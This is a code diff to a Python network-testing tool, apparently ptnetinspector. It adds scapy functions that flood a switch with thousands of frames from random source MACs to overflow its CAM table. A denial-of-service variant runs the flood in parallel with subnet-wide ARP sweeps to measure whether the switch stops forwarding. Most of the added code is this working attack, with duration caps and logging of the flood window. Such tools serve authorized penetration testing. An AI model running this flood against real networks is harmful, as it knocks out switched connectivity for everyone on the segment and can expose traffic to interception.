@@ -9,6 +9,8 @@ import csv
 import socket
 import struct
 import subprocess
+import multiprocessing
+import random
 import time
 import logging
 from dataclasses import dataclass
@@ -23,7 +25,7 @@ from scapy.layers.vrrp import VRRP, VRRPv3
 
 from ptnetinspector.entities.default_gw import DefaultGateway
 from ptnetinspector.utils.interface import Interface
-from ptnetinspector.utils.ip_utils import is_global_unicast_ipv6, is_ipv6_ula, is_valid_ipv6, is_link_local_ipv6, has_additional_data
+from ptnetinspector.utils.ip_utils import is_global_unicast_ipv6, is_ipv6_ula, is_valid_ipv6, is_link_local_ipv6, has_additional_data, convert_timestamp_to_date
 from ptnetinspector.utils.path import get_csv_path
 from ptnetinspector.send.send_ipv4 import SendIPv4
 from ptnetinspector.send.send_ipv6 import SendIPv6
@@ -218,6 +220,112 @@ class Send:
             retry_delay=0.05,
             verbose=False,
         )
+
+    @staticmethod
+    def _mac_flood_burst(interface):
+        frames = [
+            Ether(
+                src="02:00:00:%02x:%02x:%02x" % (
+                    random.randint(0, 255), random.randint(0, 255), random.randint(0, 255)),
+                dst="%02x:%02x:%02x:%02x:%02x:%02x" % (
+                    random.randint(0, 127) * 2, random.randint(0, 255), random.randint(0, 255),
+                    random.randint(0, 255), random.randint(0, 255), random.randint(0, 255)),
+            ) / Raw(load=b"\x00" * 46)
+            for _ in range(5000)
+        ]
+        sendp_with_retries(
+            packets=frames,
+            interface=interface,
+            logger=logger,
+            context="send-mac-flood",
+            retries=1,
+            retry_delay=0.05,
+            verbose=False,
+        )
+
+    @staticmethod
+    def _mac_flood_for(interface, seconds):
+        # Bounded by its own clock so an orphaned flood process (e.g. if the parent
+        # is killed) stops on its own instead of flooding forever.
+        end = time.time() + seconds
+        while time.time() < end:
+            Send._mac_flood_burst(interface)
+            time.sleep(0.01)
+
+    @staticmethod
+    def _save_flood_window(start, end):
+        with open(get_csv_path("mac_flood_window.csv"), "w", newline="") as handle:
+            writer = csv.DictWriter(handle, fieldnames=["start", "end"])
+            writer.writeheader()
+            writer.writerow({"start": start, "end": end})
+
+    @staticmethod
+    def send_mac_flood(interface, seconds=0):
+        # Flood the port with frames from random locally-administered source MACs
+        # to overflow the switch CAM table. A short pause before the flood leaves a
+        # window of normal traffic in the capture to compare against, and the start
+        # and end of the flood are written out so the capture can be split around
+        # it. A zero duration sends one burst, a positive one floods for that long.
+        if not Interface(interface).check_interface():
+            return
+        time.sleep(10)
+        start = convert_timestamp_to_date(time.time())
+        if seconds <= 0:
+            Send._mac_flood_burst(interface)
+        else:
+            end_time = time.time() + seconds
+            while time.time() < end_time:
+                Send._mac_flood_burst(interface)
+        Send._save_flood_window(start, convert_timestamp_to_date(time.time()))
+
+    @staticmethod
+    def send_mac_flood_dos(interface, seconds=45):
+        # The destructive counterpart: flood continuously for a bounded duration
+        # and at the same time sweep the local subnet with ARP requests. The ARP
+        # replies in the capture measure whether the switch still forwards unicast;
+        # a switch overwhelmed by the flood stops answering. The duration is bounded
+        # so a mistyped value cannot flood endlessly.
+        if not Interface(interface).check_interface():
+            return
+        seconds = min(max(int(seconds), 1), 600)
+        src_mac = get_if_hwaddr(interface)
+        src_ip = get_if_addr(interface)
+        targets = []
+        if src_ip and src_ip not in ("0.0.0.0", ""):
+            base = src_ip.rsplit(".", 1)[0]
+            targets = [f"{base}.{host}" for host in range(1, 255) if f"{base}.{host}" != src_ip]
+
+        def arp_sweep():
+            if not targets:
+                return
+            packets = [
+                Ether(src=src_mac, dst="ff:ff:ff:ff:ff:ff")
+                / ARP(op=1, hwsrc=src_mac, psrc=src_ip, pdst=target)
+                for target in targets
+            ]
+            sendp_with_retries(
+                packets=packets, interface=interface, logger=logger,
+                context="mac-flood-probe", retries=1, retry_delay=0.05, verbose=False,
+            )
+
+        # Baseline: measure the unicast reply rate with no flood running.
+        baseline_end = time.time() + 10
+        while time.time() < baseline_end:
+            arp_sweep()
+            time.sleep(1)
+        start = convert_timestamp_to_date(time.time())
+        # Flood from a separate process so it runs truly in parallel with the ARP
+        # probing (a thread would share the GIL and leave gaps the switch recovers
+        # in), and keep probing to see whether replies still come back.
+        flooder = multiprocessing.Process(target=Send._mac_flood_for, args=(interface, seconds + 10), daemon=True)
+        flooder.start()
+        end_time = time.time() + seconds
+        while time.time() < end_time:
+            arp_sweep()
+            time.sleep(1)
+        flooder.terminate()
+        flooder.join(timeout=5)
+        Send._save_flood_window(start, convert_timestamp_to_date(time.time()))
 
     @staticmethod
     def send_mcast_group_join_v4(interface):
